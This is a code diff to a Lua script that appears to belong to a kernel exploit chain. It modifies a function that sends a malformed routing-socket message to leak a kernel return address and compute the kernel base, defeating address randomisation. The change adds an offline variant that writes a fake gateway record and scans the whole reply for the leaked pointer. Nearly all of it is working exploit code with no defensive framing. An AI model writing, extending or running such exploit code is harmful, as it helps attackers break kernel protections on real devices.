@@ -285,13 +285,23 @@ end
 
 leak_kernel_base = function()
     local DST_LEN = 88
-    local AUTHOR = 152 + sockaddr_len(DST_LEN)
-    local MSG_LEN = AUTHOR + 256
     local AUTHOR_INDEX = 6
     local RET_SLOT = 184
 
+    -- Fully offline fallback, modeled on ufm42's wobkot fix (a1d5b0a):
+    -- when no interface has an address, send a real 16-byte sockaddr_in
+    -- for 127.0.0.1 plus a fake gateway record (rtm_addrs = RTA_DST |
+    -- RTA_GATEWAY | RTA_AUTHOR = 0x43) instead of the interface-address
+    -- record, so the kernel's route handling stays on a path that works
+    -- without an active network.
     local dst = first_interface_address()
-    if not dst then error("kaslr: no interface has an address") end
+    local offline = (dst == nil)
+    if offline then stage("kaslr: no interface address, trying offline routing shape") end
+
+    local addr_off = 152
+    local gw_off = addr_off + (offline and 16 or 0)
+    local author_off = gw_off + (offline and DST_LEN or sockaddr_len(DST_LEN))
+    local MSG_LEN = author_off + 256
 
     local fd = sysint(syscall.socket, AF_ROUTE, SOCK_RAW, 0)
     if fd < 0 then error("kaslr: routing socket is gated") end
@@ -306,17 +316,27 @@ leak_kernel_base = function()
     memory.write_byte(msg + 1, bit32.band(bit32.rshift(MSG_LEN, 8), 0xff))
     memory.write_byte(msg + 2, 5) -- rtm_version
     memory.write_byte(msg + 3, 0x04) -- rtm_get
-    memory.write_dword(msg + 12, 0x41) -- rta_dst | rta_author
+    memory.write_dword(msg + 12, offline and 0x43 or 0x41) -- rta_dst [| rta_gateway] | rta_author
     memory.write_dword(msg + 20, 0x1234) -- rtm_seq
-    memory.write_byte(msg + 152, DST_LEN)
-    memory.write_byte(msg + 153, AF_INET)
-    memory.write_dword(msg + 156, bit32.bor(
-        bit32.lshift(dst[4], 24), bit32.lshift(dst[3], 16), bit32.lshift(dst[2], 8), dst[1]))
-    memory.write_byte(msg + AUTHOR, 255)
-    memory.write_byte(msg + AUTHOR + 1, AF_INET6)
+
+    if offline then
+        memory.write_byte(msg + addr_off, 16) -- sa_len
+        memory.write_byte(msg + addr_off + 1, AF_INET) -- sa_family
+        memory.write_word(msg + addr_off + 2, 0) -- sin_port
+        memory.write_dword(msg + addr_off + 4, 0x0100007f) -- 127.0.0.1
+        memory.write_byte(msg + gw_off, DST_LEN) -- fake gateway record
+        memory.write_byte(msg + gw_off + 1, AF_INET)
+    else
+        memory.write_byte(msg + addr_off, DST_LEN)
+        memory.write_byte(msg + addr_off + 1, AF_INET)
+        memory.write_dword(msg + addr_off + 4, bit32.bor(
+            bit32.lshift(dst[4], 24), bit32.lshift(dst[3], 16), bit32.lshift(dst[2], 8), dst[1]))
+    end
+    memory.write_byte(msg + author_off, 255)
+    memory.write_byte(msg + author_off + 1, AF_INET6)
 
     if sysint(syscall.write, fd, msg, MSG_LEN) < 0 then
-        error("kaslr: routing socket rejected the request")
+        error("kaslr: routing socket rejected the request" .. (offline and " (offline shape)" or ""))
     end
 
     local reply = memory.alloc(4096)
@@ -340,13 +360,57 @@ leak_kernel_base = function()
             cursor = cursor + sockaddr_len(memory.read_byte(reply + cursor):tonumber())
         end
     end
-    if author == 0 or author + 200 > len then
-        error("kaslr: reply carries no author record")
+
+    local function is_expected_ret(v)
+        return v and v.h == 0xffffffff and
+            bit32.band(v.l, 0xffff) == bit32.band(off.kaslr.retLow16, 0xffff)
     end
 
-    local ret = memory.read_qword(reply + author + RET_SLOT)
-    if ret.h ~= 0xffffffff or bit32.band(ret.l, 0xffff) ~= bit32.band(off.kaslr.retLow16, 0xffff) then
-        error("kaslr: author+" .. RET_SLOT .. " = " .. hex(ret) .. " is not the expected return address")
+    local ret, saw_ret = nil, false
+    if author == 0 or author + 200 > len then
+        if not offline then error("kaslr: reply carries no author record") end
+    else
+        ret = memory.read_qword(reply + author + RET_SLOT)
+        saw_ret = true
+    end
+
+    if not is_expected_ret(ret) then
+        -- Offline shape only: the kernel may place the leak at a different
+        -- offset in the reply. Scan the whole reply and only accept it when
+        -- exactly one value matches the strict kernel-address signature, so a
+        -- wrong kbase can never be computed from an ambiguous match. The
+        -- online path keeps its original fail-fast behavior.
+        if not offline then
+            error("kaslr: author+" .. RET_SLOT .. " = " .. hex(ret) ..
+                " is not the expected return address")
+        end
+        local found, hits = nil, 0
+        for at = 0, len - 8 do
+            local lo = memory.read_dword(reply + at)
+            local hi = memory.read_dword(reply + at + 4)
+            if lo and hi then
+                local candidate = uint64({ h = hi.l, l = lo.l })
+                if is_expected_ret(candidate) then
+                    hits = hits + 1
+                    found = candidate
+                    if hits > 1 then break end
+                end
+            end
+        end
+        if hits ~= 1 then
+            local detail
+            if saw_ret then
+                detail = "author+" .. RET_SLOT .. " = " .. hex(ret)
+            elseif author == 0 then
+                detail = "the reply carries no author record"
+            else
+                detail = "the reply is too short"
+            end
+            error("kaslr: " .. detail ..
+                " does not hold the expected return address (scan hits: " .. hits .. ")")
+        end
+        stage("kaslr: return address recovered by full-reply scan")
+        ret = found
     end
 
     kbase = uint64({ h = ret.h, l = (ret.l - off.kaslr.retStatic) % 0x100000000 })
